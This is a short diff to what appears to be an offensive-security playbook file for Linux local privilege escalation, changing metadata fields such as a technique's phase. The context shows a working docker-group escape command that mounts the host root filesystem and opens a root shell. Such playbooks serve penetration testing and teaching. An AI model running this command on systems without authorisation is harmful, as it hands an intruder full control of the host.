@@ -1,5 +1,6 @@
 id: linux-privesc
 title: Linux Local Privilege Escalation
+kind: service
 category: privesc
 description: Comprehensive methodology for escalating privileges on compromised Linux machines. Covers sudo rights, SUID binaries, docker group socket escapes, capabilities, writable cron jobs, and unshadow.
 triggers: {}
@@ -52,7 +53,7 @@ techniques:
       - suid
   - id: linux-docker-escape
     title: Privilege Escalation via Docker Group / Socket
-    phase: exploitation
+    phase: foothold
     purpose: If current user belongs to "docker" group or has write access to `/var/run/docker.sock`, mount host root filesystem inside a container.
     commands:
       - cmd: docker run -v /:/mnt --rm -it alpine chroot /mnt sh
